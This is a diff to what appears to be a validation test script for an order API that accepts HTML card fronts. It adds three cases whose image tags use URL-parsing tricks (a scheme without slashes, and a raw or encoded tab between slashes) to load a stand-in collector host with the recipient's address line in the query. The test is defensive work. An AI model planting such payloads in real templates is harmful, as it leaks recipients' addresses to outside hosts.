@@ -157,6 +157,20 @@ def main() -> None:
             },
         ),
         "size_as_a_list": order("eddie", size=["6x4"]),
+        # Found by the final review of the third round: browsers read these as
+        # remote URLs too.
+        "remote_image_scheme_without_slashes": order(
+            "eddie",
+            frontHTML='<img src="https:collector.invalid/p?a={{to.addressLine1}}">',
+        ),
+        "remote_image_tab_between_slashes": order(
+            "eddie",
+            frontHTML='<img src="/\t/collector.invalid/p?a={{to.addressLine1}}">',
+        ),
+        "remote_image_encoded_tab_between_slashes": order(
+            "eddie",
+            frontHTML='<img src="/&#9;/collector.invalid/p?a={{to.addressLine1}}">',
+        ),
     }
     for name, body in cases.items():
         code, why = request(labels, "POST", create, body)
